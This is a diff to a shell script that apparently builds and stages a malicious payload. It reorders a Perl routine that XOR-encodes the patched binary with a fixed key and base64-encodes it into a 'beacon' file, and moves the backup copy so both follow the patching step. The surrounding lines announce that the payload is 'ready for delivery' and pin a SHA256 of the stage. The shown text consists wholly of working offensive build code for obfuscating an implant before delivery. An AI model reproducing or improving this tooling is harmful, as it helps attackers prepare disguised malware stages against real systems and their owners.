@@ -303,18 +303,6 @@ if [[ ! -f "$OUTPUT" ]]; then
     exit 1
 fi
 
-perl -e '
-    $key = 0x33;
-    open my $fh, "<", $ARGV[0] or die $!;
-    binmode $fh;
-    while (read($fh, $byte, 1)) {
-        print chr(ord($byte) ^ $key);
-    }
-' "$OUTPUT" | base64 > "$BEACON"
-
-echo "[+] Backup: $OUTPUT -> $BACKUP"
-cp "$OUTPUT" "$BACKUP"
-
 crc32() {
     python3 -c "
 import sys
@@ -362,6 +350,20 @@ else
 fi
 
 echo "[+] Payload ready for delivery!"
+
+# Encrypt/backup the FINAL patched binary so beacon.enc, stub SHA256 and
+# $OUTPUT all commit to the same bytes.
+perl -e '
+    $key = 0x33;
+    open my $fh, "<", $ARGV[0] or die $!;
+    binmode $fh;
+    while (read($fh, $byte, 1)) {
+        print chr(ord($byte) ^ $key);
+    }
+' "$OUTPUT" | base64 > "$BEACON"
+
+echo "[+] Backup: $OUTPUT -> $BACKUP"
+cp "$OUTPUT" "$BACKUP"
 
 STAGE_SHA_HEX="$(sha256sum "$OUTPUT" | cut -d' ' -f1)"
 echo "[+] Stage integrity pinned: $STAGE_SHA_HEX"
